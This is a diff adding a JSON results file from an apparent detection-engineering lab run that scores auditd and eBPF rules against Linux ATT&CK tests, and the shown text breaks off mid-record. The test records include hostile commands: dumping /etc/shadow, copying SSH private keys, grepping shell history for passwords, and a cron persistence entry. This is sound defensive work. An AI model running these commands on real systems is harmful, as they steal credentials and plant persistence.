@@ -1,0 +1,4044 @@
+{
+  "summary": {
+    "techniques": 44,
+    "techniques_caught": 38,
+    "techniques_partial": 2,
+    "techniques_hunting": 1,
+    "techniques_missed": 3,
+    "tactics": 12,
+    "tests": 65,
+    "tests_detected": 59,
+    "tests_detected_other": 2,
+    "tests_hunting": 1,
+    "tests_missed": 3,
+    "variants": 11,
+    "variants_detected": 9,
+    "rules": 64,
+    "rules_never_fired": 1,
+    "baseline_false_positive_rules": 4,
+    "baseline_alert_false_positives": 0,
+    "audit_records": 20430,
+    "audit_events": 4691,
+    "attack_version": "20.1",
+    "art_commit": "a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6",
+    "run_date": "2026-12-19",
+    "ebpf_events": 15,
+    "tests_detected_by_auditd": 56,
+    "tests_detected_only_by_ebpf": 3,
+    "rules_ebpf": 4,
+    "chain_rules_fired": 17,
+    "chain_alerts": 14
+  },
+  "techniques": [
+    {
+      "technique": "T1082",
+      "name": "System Information Discovery",
+      "tactic": "discovery",
+      "status": "missed",
+      "tests": [
+        "T1082-os-info"
+      ],
+      "detected_tests": 0
+    },
+    {
+      "technique": "T1087.001",
+      "name": "Account Discovery: Local Account",
+      "tactic": "discovery",
+      "status": "caught",
+      "tests": [
+        "T1087.001-uid0"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1033",
+      "name": "System Owner/User Discovery",
+      "tactic": "discovery",
+      "status": "missed",
+      "tests": [
+        "T1033-users-w-who"
+      ],
+      "detected_tests": 0
+    },
+    {
+      "technique": "T1049",
+      "name": "System Network Connections Discovery",
+      "tactic": "discovery",
+      "status": "missed",
+      "tests": [
+        "T1049-ss"
+      ],
+      "detected_tests": 0
+    },
+    {
+      "technique": "T1518.001",
+      "name": "Software Discovery: Security Software Discovery",
+      "tactic": "discovery",
+      "status": "caught",
+      "tests": [
+        "T1518.001-ps-grep"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1046",
+      "name": "Network Service Discovery",
+      "tactic": "discovery",
+      "status": "caught",
+      "tests": [
+        "T1046-devtcp-scan"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1003.008",
+      "name": "OS Credential Dumping: /etc/passwd and /etc/shadow",
+      "tactic": "credential-access",
+      "status": "caught",
+      "tests": [
+        "T1003.008-cat-shadow",
+        "T1003.008-shell-builtins",
+        "T1003.008-python-read"
+      ],
+      "detected_tests": 3
+    },
+    {
+      "technique": "T1552.004",
+      "name": "Unsecured Credentials: Private Keys",
+      "tactic": "credential-access",
+      "status": "caught",
+      "tests": [
+        "T1552.004-find-keys",
+        "T1552.004-copy-keys"
+      ],
+      "detected_tests": 2
+    },
+    {
+      "technique": "T1552.003",
+      "name": "Unsecured Credentials: Bash History",
+      "tactic": "credential-access",
+      "status": "caught",
+      "tests": [
+        "T1552.003-grep-history"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1053.003",
+      "name": "Scheduled Task/Job: Cron",
+      "tactic": "persistence",
+      "status": "caught",
+      "tests": [
+        "T1053.003-crontab",
+        "T1053.003-cron-d",
+        "T1053.003-python-cron-d"
+      ],
+      "detected_tests": 3
+    },
+    {
+      "technique": "T1136.001",
+      "name": "Create Account: Local Account",
+      "tactic": "persistence",
+      "status": "caught",
+      "tests": [
+        "T1136.001-useradd"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1098.004",
+      "name": "Account Manipulation: SSH Authorized Keys",
+      "tactic": "persistence",
+      "status": "caught",
+      "tests": [
+        "T1098.004-rewrite-keys"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1543.002",
+      "name": "Create or Modify System Process: Systemd Service",
+      "tactic": "persistence",
+      "status": "caught",
+      "tests": [
+        "T1543.002-unit-file"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1546.004",
+      "name": "Event Triggered Execution: Unix Shell Configuration Modification",
+      "tactic": "persistence",
+      "status": "caught",
+      "tests": [
+        "T1546.004-bashrc",
+        "T1546.004-etc-profile"
+      ],
+      "detected_tests": 2
+    },
+    {
+      "technique": "T1037.004",
+      "name": "Boot or Logon Initialization Scripts: RC Scripts",
+      "tactic": "persistence",
+      "status": "caught",
+      "tests": [
+        "T1037.004-rc-local"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1053.002",
+      "name": "Scheduled Task/Job: At",
+      "tactic": "persistence",
+      "status": "caught",
+      "tests": [
+        "T1053.002-at-job"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1547.006",
+      "name": "Boot or Logon Autostart Execution: Kernel Modules and Extensions",
+      "tactic": "persistence",
+      "status": "caught",
+      "tests": [
+        "T1547.006-insmod-from-tmp"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1098.007",
+      "name": "Account Manipulation: Additional Local or Domain Groups",
+      "tactic": "persistence",
+      "status": "caught",
+      "tests": [
+        "T1098.007-usermod-sudo"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1548.001",
+      "name": "Abuse Elevation Control Mechanism: Setuid and Setgid",
+      "tactic": "privilege-escalation",
+      "status": "caught",
+      "tests": [
+        "T1548.001-chmod-setuid",
+        "T1548.001-setcap"
+      ],
+      "detected_tests": 2
+    },
+    {
+      "technique": "T1548.003",
+      "name": "Abuse Elevation Control Mechanism: Sudo and Sudo Caching",
+      "tactic": "privilege-escalation",
+      "status": "caught",
+      "tests": [
+        "T1548.003-tty-tickets"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1574.006",
+      "name": "Hijack Execution Flow: Dynamic Linker Hijacking",
+      "tactic": "stealth",
+      "status": "caught",
+      "tests": [
+        "T1574.006-ld-so-preload",
+        "T1574.006-ld-preload-env"
+      ],
+      "detected_tests": 2
+    },
+    {
+      "technique": "T1070.003",
+      "name": "Indicator Removal: Clear Command History",
+      "tactic": "stealth",
+      "status": "caught",
+      "tests": [
+        "T1070.003-rm-history",
+        "T1070.003-ln-devnull",
+        "T1070.003-history-c"
+      ],
+      "detected_tests": 3
+    },
+    {
+      "technique": "T1685.006",
+      "name": "Disable or Modify Tools: Clear Linux or Mac System Logs",
+      "tactic": "defense-impairment",
+      "status": "caught",
+      "tests": [
+        "T1685.006-overwrite-wtmp",
+        "T1685.006-truncate-btmp-lastlog"
+      ],
+      "detected_tests": 2
+    },
+    {
+      "technique": "T1070.004",
+      "name": "Indicator Removal: File Deletion",
+      "tactic": "stealth",
+      "status": "caught",
+      "tests": [
+        "T1070.004-shred"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1070.006",
+      "name": "Indicator Removal: Timestomp",
+      "tactic": "stealth",
+      "status": "caught",
+      "tests": [
+        "T1070.006-touch-t",
+        "T1070.006-touch-reference"
+      ],
+      "detected_tests": 2
+    },
+    {
+      "technique": "T1140",
+      "name": "Deobfuscate/Decode Files or Information",
+      "tactic": "stealth",
+      "status": "hunting",
+      "tests": [
+        "T1140-base64-d"
+      ],
+      "detected_tests": 0
+    },
+    {
+      "technique": "T1036.005",
+      "name": "Masquerading: Match Legitimate Resource Name or Location",
+      "tactic": "stealth",
+      "status": "caught",
+      "tests": [
+        "T1036.005-dot-dot-dot-dir"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1036.003",
+      "name": "Masquerading: Rename Legitimate Utilities",
+      "tactic": "stealth",
+      "status": "caught",
+      "tests": [
+        "T1036.003-fake-crond"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1564.001",
+      "name": "Hide Artifacts: Hidden Files and Directories",
+      "tactic": "stealth",
+      "status": "caught",
+      "tests": [
+        "T1564.001-hidden-dir"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1685.004",
+      "name": "Disable or Modify Tools: Disable or Modify Linux Audit System Log",
+      "tactic": "defense-impairment",
+      "status": "caught",
+      "tests": [
+        "T1685.004-delete-all-rules",
+        "T1685.004-disable-auditing",
+        "T1685.004-remove-one-watch"
+      ],
+      "detected_tests": 3
+    },
+    {
+      "technique": "T1685",
+      "name": "Disable or Modify Tools",
+      "tactic": "defense-impairment",
+      "status": "caught",
+      "tests": [
+        "T1685-kill-auditd"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1222.002",
+      "name": "File and Directory Permissions Modification: Linux and Mac File and Directory Permissions Modification",
+      "tactic": "defense-impairment",
+      "status": "caught",
+      "tests": [
+        "T1222.002-chattr-remove-immutable"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1059.004",
+      "name": "Command and Scripting Interpreter: Unix Shell",
+      "tactic": "execution",
+      "status": "caught",
+      "tests": [
+        "T1059.004-tmp-script",
+        "T1059.004-awk-shell",
+        "T1059.004-base64-to-bash"
+      ],
+      "detected_tests": 3
+    },
+    {
+      "technique": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "tactic": "execution",
+      "status": "caught",
+      "tests": [
+        "T1059.006-pty-spawn"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1003.007",
+      "name": "OS Credential Dumping: Proc Filesystem",
+      "tactic": "credential-access",
+      "status": "caught",
+      "tests": [
+        "T1003.007-dd-proc-mem",
+        "T1003.007-python-script"
+      ],
+      "detected_tests": 2
+    },
+    {
+      "technique": "T1552.001",
+      "name": "Unsecured Credentials: Credentials In Files",
+      "tactic": "credential-access",
+      "status": "caught",
+      "tests": [
+        "T1552.001-grep-passwords"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1110.001",
+      "name": "Brute Force: Password Guessing",
+      "tactic": "credential-access",
+      "status": "caught",
+      "tests": [
+        "T1110.001-ssh-guessing"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1021.004",
+      "name": "Remote Services: SSH",
+      "tactic": "lateral-movement",
+      "status": "caught",
+      "tests": [
+        "T1021.004-ssh-stolen-key"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1560.001",
+      "name": "Archive Collected Data: Archive via Utility",
+      "tactic": "collection",
+      "status": "caught",
+      "tests": [
+        "T1560.001-tar-home"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1105",
+      "name": "Ingress Tool Transfer",
+      "tactic": "command-and-control",
+      "status": "partial",
+      "tests": [
+        "T1105-curl-download-run",
+        "T1105-python-download"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1095",
+      "name": "Non-Application Layer Protocol",
+      "tactic": "command-and-control",
+      "status": "partial",
+      "tests": [
+        "T1095-bash-devtcp-revshell",
+        "T1095-mkfifo-nc-revshell",
+        "T1095-python-revshell"
+      ],
+      "detected_tests": 2
+    },
+    {
+      "technique": "T1048.003",
+      "name": "Exfiltration Over Alternative Protocol: Unencrypted Non-C2 Protocol",
+      "tactic": "exfiltration",
+      "status": "caught",
+      "tests": [
+        "T1048.003-curl-post"
+      ],
+      "detected_tests": 1
+    },
+    {
+      "technique": "T1496.001",
+      "name": "Resource Hijacking: Compute Hijacking",
+      "tactic": "impact",
+      "status": "caught",
+      "tests": [
+        "T1496.001-xmrig-beacon",
+        "T1496.001-renamed-miner"
+      ],
+      "detected_tests": 2
+    },
+    {
+      "technique": "T1485",
+      "name": "Data Destruction",
+      "tactic": "impact",
+      "status": "caught",
+      "tests": [
+        "T1485-dd-overwrite"
+      ],
+      "detected_tests": 1
+    }
+  ],
+  "tests": [
+    {
+      "id": "T1082-os-info",
+      "technique": "T1082",
+      "technique_name": "System Information Discovery",
+      "tactic": "discovery",
+      "source": "art",
+      "guid": "cccb070c-df86-4216-a5bc-9fb60c74e27c",
+      "test_name": "List OS Information",
+      "variant": false,
+      "command": "uname -a >> \"/tmp/T1082.txt\"\nif [ -f /etc/lsb-release ]; then cat /etc/lsb-release >> \"/tmp/T1082.txt\"; fi\nif [ -f /etc/redhat-release ]; then cat /etc/redhat-release >> \"/tmp/T1082.txt\"; fi\nif [ -f /etc/issue ]; then cat /etc/issue >> \"/tmp/T1082.txt\"; fi\nif [ -f /etc/os-release ]; then cat /etc/os-release >> \"/tmp/T1082.txt\"; fi\nuptime >> \"/tmp/T1082.txt\"\ncat \"/tmp/T1082.txt\" 2>/dev/null\n",
+      "session": "422",
+      "exit": 0,
+      "outcome": "missed",
+      "detected_by": [],
+      "rules_fired": []
+    },
+    {
+      "id": "T1087.001-uid0",
+      "technique": "T1087.001",
+      "technique_name": "Account Discovery: Local Account",
+      "tactic": "discovery",
+      "source": "art",
+      "guid": "c955a599-3653-4fe5-b631-f11c00eb0397",
+      "test_name": "View accounts with UID 0",
+      "variant": false,
+      "command": "grep 'x:0:' /etc/passwd > /tmp/T1087.001.txt\ngrep '*:0:' /etc/passwd >> /tmp/T1087.001.txt\ncat /tmp/T1087.001.txt 2>/dev/null\n",
+      "session": "424",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "c1a01005-3fc9-5bca-bc75-c45a36f9c6bc",
+          "title": "Search for UID 0 Accounts",
+          "level": "medium",
+          "techniques": [
+            "T1087.001"
+          ],
+          "kind": "detection",
+          "events": 3,
+          "sample": "{\"EventTime\": \"1797640463.506\", \"Session\": \"424\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5225\", \"ParentProcessId\": \"5159\", \"Image\": \"/usr/bin/dash\", \"OriginalArgv0\": \"sh\", \"CommandLine\": \"sh -c grep 'x:0:' /etc/passwd > /tmp/T1087.001.txt\\ngrep '*:0:' /etc/passwd >> /tmp/T1087.001.txt\\ncat /tmp/T1087.001.txt 2>/dev/null\", \"CurrentDirectory\": \"/tmp/lab-work\", \"Comm\": \"sh\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1033-users-w-who",
+      "technique": "T1033",
+      "technique_name": "System Owner/User Discovery",
+      "tactic": "discovery",
+      "source": "art",
+      "guid": "2a9b677d-a230-44f4-ad86-782df1ef108c",
+      "test_name": "System Owner/User Discovery",
+      "variant": false,
+      "command": "users\nw\nwho\n",
+      "session": "426",
+      "exit": 0,
+      "outcome": "missed",
+      "detected_by": [],
+      "rules_fired": []
+    },
+    {
+      "id": "T1049-ss",
+      "technique": "T1049",
+      "technique_name": "System Network Connections Discovery",
+      "tactic": "discovery",
+      "source": "art",
+      "guid": "bcf05343-ef1d-4052-8a27-b00c9be42b9f",
+      "test_name": "System Network Connections Discovery via ss or lsof (Linux/MacOS)",
+      "variant": false,
+      "command": "if command -v ss >/dev/null 2>&1; then ss -antp 2>/dev/null || ss -ant; ss -aunp 2>/dev/null || true; else lsof -i -nP 2>/dev/null || true; fi\n",
+      "session": "427",
+      "exit": 0,
+      "outcome": "missed",
+      "detected_by": [],
+      "rules_fired": []
+    },
+    {
+      "id": "T1518.001-ps-grep",
+      "technique": "T1518.001",
+      "technique_name": "Software Discovery: Security Software Discovery",
+      "tactic": "discovery",
+      "source": "art",
+      "guid": "23b91cd2-c99c-4002-9e41-317c63e024a2",
+      "test_name": "Security Software Discovery - ps (Linux)",
+      "variant": false,
+      "command": "ps aux | egrep 'falcond|nessusd|cbagentd|td-agent|packetbeat|filebeat|auditbeat|osqueryd'\n",
+      "session": "428",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "630ba2ba-859b-5750-8d27-547a3990ecab",
+          "title": "Security Tool Enumeration",
+          "level": "medium",
+          "techniques": [
+            "T1518.001"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640466.578\", \"Session\": \"428\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5240\", \"ParentProcessId\": \"5238\", \"Image\": \"/usr/bin/grep\", \"OriginalArgv0\": \"grep\", \"CommandLine\": \"grep -E falcond|nessusd|cbagentd|td-agent|packetbeat|filebeat|auditbeat|osqueryd\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c ps aux | egrep 'falcond|nessusd|cbagentd|td-agent|packetbeat|filebeat|auditbeat|osqueryd'\", \"Comm\": \"grep\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1046-devtcp-scan",
+      "technique": "T1046",
+      "technique_name": "Network Service Discovery",
+      "tactic": "discovery",
+      "source": "custom",
+      "guid": "",
+      "test_name": "bash /dev/tcp port sweep",
+      "variant": false,
+      "command": "for port in $(seq 1 300); do (echo >/dev/tcp/127.0.0.1/$port) >/dev/null 2>&1 && echo \"port $port open\"; done\nexit 0\n",
+      "session": "429",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "aee11a0b-4c5f-5f63-a426-fdc8a69c3e16",
+          "title": "Port Sweep from a Single Process",
+          "level": "high",
+          "techniques": [
+            "T1046"
+          ],
+          "kind": "correlation",
+          "events": 36,
+          "sample": "value_count=27 over 27 events, group {'Session': '429', 'Image': '/usr/bin/bash'}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "0bb18a9a-87d4-5f23-9fe9-79542b6da0db",
+          "title": "Script Interpreter Opened a Network Connection",
+          "level": "low",
+          "techniques": [
+            "T1059",
+            "T1105"
+          ],
+          "kind": "detection",
+          "events": 300,
+          "sample": "{\"EventTime\": \"1797640467.598\", \"Session\": \"429\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5243\", \"Image\": \"/usr/bin/bash\", \"Comm\": \"bash\", \"Key\": \"net_connect\", \"Initiated\": \"true\", \"Family\": \"ipv4\", \"DestinationIp\": \"127.0.0.1\", \"DestinationPort\": \"1\", \"Success\": \"no\"}",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1003.008-cat-shadow",
+      "technique": "T1003.008",
+      "technique_name": "OS Credential Dumping: /etc/passwd and /etc/shadow",
+      "tactic": "credential-access",
+      "source": "art",
+      "guid": "3723ab77-c546-403c-8fb4-bb577033b235",
+      "test_name": "Access /etc/shadow (Local)",
+      "variant": false,
+      "command": "sudo cat /etc/shadow > /tmp/T1003.008.txt\ncat /tmp/T1003.008.txt\n",
+      "session": "430",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "eb595bcc-7fe5-5917-9f03-e13f9ed97ebe",
+          "title": "Shadow File Named on Command Line",
+          "level": "high",
+          "techniques": [
+            "T1003.008"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640468.770\", \"Session\": \"430\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5545\", \"ParentProcessId\": \"5544\", \"Image\": \"/usr/bin/cat\", \"OriginalArgv0\": \"cat\", \"CommandLine\": \"cat /etc/shadow\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/sudo\", \"ParentCommandLine\": \"sudo cat /etc/shadow\", \"Comm\": \"cat\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "c33297f1-3d61-5d9c-9219-92ed9150a33c",
+          "title": "Shadow File Read by Unexpected Process",
+          "level": "high",
+          "techniques": [
+            "T1003.008"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640468.770\", \"Session\": \"430\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5545\", \"Image\": \"/usr/bin/cat\", \"Comm\": \"cat\", \"Key\": \"shadow\", \"Syscall\": \"openat\", \"Operation\": \"read\", \"TargetFilename\": \"/etc/shadow\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1003.008-shell-builtins",
+      "technique": "T1003.008",
+      "technique_name": "OS Credential Dumping: /etc/passwd and /etc/shadow",
+      "tactic": "credential-access",
+      "source": "art",
+      "guid": "f5aa6543-6cb2-4fae-b9c2-b96e14721713",
+      "test_name": "Access /etc/{shadow,passwd,master.passwd} with shell builtins",
+      "variant": true,
+      "command": "testcat(){ (while read line; do echo $line >> /tmp/T1003.008.txt; done < $1) }\n[ \"$(uname)\" = 'FreeBSD' ] && testcat /etc/master.passwd\ntestcat /etc/passwd\ntestcat /etc/shadow\n",
+      "session": "432",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "c33297f1-3d61-5d9c-9219-92ed9150a33c",
+          "title": "Shadow File Read by Unexpected Process",
+          "level": "high",
+          "techniques": [
+            "T1003.008"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640469.790\", \"Session\": \"432\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5550\", \"Image\": \"/usr/bin/dash\", \"Comm\": \"sh\", \"Key\": \"shadow\", \"Syscall\": \"openat\", \"Operation\": \"read\", \"TargetFilename\": \"/etc/shadow\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1003.008-python-read",
+      "technique": "T1003.008",
+      "technique_name": "OS Credential Dumping: /etc/passwd and /etc/shadow",
+      "tactic": "credential-access",
+      "source": "custom",
+      "guid": "",
+      "test_name": "read /etc/shadow from python, no child process",
+      "variant": true,
+      "command": "python3 -c \"d=open('/etc/shadow').read(); open('/tmp/T1003.008-py.txt','w').write(d)\"\n",
+      "session": "434",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "c33297f1-3d61-5d9c-9219-92ed9150a33c",
+          "title": "Shadow File Read by Unexpected Process",
+          "level": "high",
+          "techniques": [
+            "T1003.008"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640470.818\", \"Session\": \"434\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5554\", \"Image\": \"/usr/bin/python3.13\", \"Comm\": \"python3\", \"Key\": \"shadow\", \"Syscall\": \"openat\", \"Operation\": \"read\", \"TargetFilename\": \"/etc/shadow\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1552.004-find-keys",
+      "technique": "T1552.004",
+      "technique_name": "Unsecured Credentials: Private Keys",
+      "tactic": "credential-access",
+      "source": "art",
+      "guid": "46959285-906d-40fa-9437-5a439accd878",
+      "test_name": "Discover Private SSH Keys",
+      "variant": false,
+      "command": "find /home /root -name \"id_rsa\" -type f -exec sh -c 'echo \"=== $1 ===\" >> /tmp/creds.txt; cat \"$1\" >> /tmp/creds.txt' _ {} \\; 2>/dev/null\nexit 0\n",
+      "session": "436",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "3569b9eb-2ea7-5a4e-94d6-d8e348be7f50",
+          "title": "Search for SSH or TLS Private Keys",
+          "level": "medium",
+          "techniques": [
+            "T1552.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640471.854\", \"Session\": \"436\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5558\", \"ParentProcessId\": \"5557\", \"Image\": \"/usr/bin/find\", \"OriginalArgv0\": \"find\", \"CommandLine\": \"find /home /root -name id_rsa -type f -exec sh -c echo \\\"=== $1 ===\\\" >> /tmp/creds.txt; cat \\\"$1\\\" >> /tmp/creds.txt _ {} ;\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c find /home /root -name \\\"id_rsa\\\" -type f -exec sh -c 'echo \\\"=== $1 ===\\\" >> /tmp/creds.txt; cat \\\"$1\\\" >> /tmp/creds.txt' _ {} \\\\; 2>/dev/null\\nexit 0\", \"Comm\": \"find\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "ea8fa9da-94bf-5835-b75a-bf1bb42f14d3",
+          "title": "Shell Spawned by a Non-Shell Program (GTFOBins Pattern)",
+          "level": "medium",
+          "techniques": [
+            "T1059.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640471.938\", \"Session\": \"436\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5559\", \"ParentProcessId\": \"5558\", \"Image\": \"/usr/bin/dash\", \"OriginalArgv0\": \"sh\", \"CommandLine\": \"sh -c echo \\\"=== $1 ===\\\" >> /tmp/creds.txt; cat \\\"$1\\\" >> /tmp/creds.txt _ /home/labvictim/.ssh/id_rsa\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/find\", \"ParentCommandLine\": \"find /home /root -name id_rsa -type f -exec sh -c echo \\\"=== $1 ===\\\" >> /tmp/creds.txt; cat \\\"$1\\\" >> /tmp/creds.txt _ {} ;\", \"Comm\": \"sh\"}",
+          "sensor": "auditd",
+          "maps_to_test": false
+        }
+      ]
+    },
+    {
+      "id": "T1552.004-copy-keys",
+      "technique": "T1552.004",
+      "technique_name": "Unsecured Credentials: Private Keys",
+      "tactic": "credential-access",
+      "source": "art",
+      "guid": "7c247dc7-5128-4643-907b-73a76d9135c3",
+      "test_name": "Copy Private SSH Keys with CP",
+      "variant": false,
+      "command": "mkdir /tmp/art-staging\nfind /home /root -name id_rsa 2>/dev/null -exec cp --parents {} /tmp/art-staging \\;\nexit 0\n",
+      "session": "438",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "3569b9eb-2ea7-5a4e-94d6-d8e348be7f50",
+          "title": "Search for SSH or TLS Private Keys",
+          "level": "medium",
+          "techniques": [
+            "T1552.004"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640473.106\", \"Session\": \"438\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5566\", \"ParentProcessId\": \"5564\", \"Image\": \"/usr/bin/find\", \"OriginalArgv0\": \"find\", \"CommandLine\": \"find /home /root -name id_rsa -exec cp --parents {} /tmp/art-staging ;\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c mkdir /tmp/art-staging\\nfind /home /root -name id_rsa 2>/dev/null -exec cp --parents {} /tmp/art-staging \\\\;\\nexit 0\", \"Comm\": \"find\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1552.003-grep-history",
+      "technique": "T1552.003",
+      "technique_name": "Unsecured Credentials: Bash History",
+      "tactic": "credential-access",
+      "source": "art",
+      "guid": "3cfde62b-7c33-4b26-a61e-755d6131c8ce",
+      "test_name": "Search Through Bash History",
+      "variant": false,
+      "command": "cat ~/.bash_history | grep -e '-p ' -e 'pass' -e 'ssh' > /tmp/loot.txt\n",
+      "session": "440",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "1600a9b2-116d-5846-b61b-c13264f06c46",
+          "title": "Shell History Read for Secrets",
+          "level": "medium",
+          "techniques": [
+            "T1552.003"
+          ],
+          "kind": "detection",
+          "events": 1,
+          "sample": "{\"EventTime\": \"1797640474.174\", \"Session\": \"440\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5571\", \"ParentProcessId\": \"5570\", \"Image\": \"/usr/bin/cat\", \"OriginalArgv0\": \"cat\", \"CommandLine\": \"cat /root/.bash_history\", \"CurrentDirectory\": \"/tmp/lab-work\", \"ParentImage\": \"/usr/bin/dash\", \"ParentCommandLine\": \"sh -c cat ~/.bash_history | grep -e '-p ' -e 'pass' -e 'ssh' > /tmp/loot.txt\", \"Comm\": \"cat\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        }
+      ]
+    },
+    {
+      "id": "T1053.003-crontab",
+      "technique": "T1053.003",
+      "technique_name": "Scheduled Task/Job: Cron",
+      "tactic": "persistence",
+      "source": "art",
+      "guid": "435057fb-74b1-410e-9403-d81baf194f75",
+      "test_name": "Cron - Replace crontab with referenced file",
+      "variant": false,
+      "command": "crontab -l > /tmp/notevil\necho \"* * * * * /tmp/evil.sh\" > /tmp/persistevil && crontab /tmp/persistevil\n",
+      "session": "442",
+      "exit": 0,
+      "outcome": "detected",
+      "detected_by": [
+        "auditd"
+      ],
+      "rules_fired": [
+        {
+          "rule_id": "5588695f-c780-55b2-8cc1-077b8b1e6d43",
+          "title": "Cron Configuration Written",
+          "level": "medium",
+          "techniques": [
+            "T1053.003"
+          ],
+          "kind": "detection",
+          "events": 2,
+          "sample": "{\"EventTime\": \"1797640475.198\", \"Session\": \"442\", \"Uid\": \"0\", \"User\": \"root\", \"ProcessId\": \"5577\", \"Image\": \"/usr/bin/crontab\", \"Comm\": \"crontab\", \"Key\": \"cron\", \"Syscall\": \"openat\", \"Operation\": \"create\", \"TargetFilename\": \"/var/spool/cron/crontabs/tmp.an2SEr\", \"Success\": \"yes\"}",
+          "sensor": "auditd",
+          "maps_to_test": true
+        },
+        {
+          "rule_id": "64dbe1ec-a94f-5e6d-a5fa-e816ed764b57",
+          "title": "Crontab Replaced from a File or Editor",
+          "level": "low",
+          "techniques": [
+            "T1053.003"
+          ],
+          "kind": "detection",
+          "events": 1,
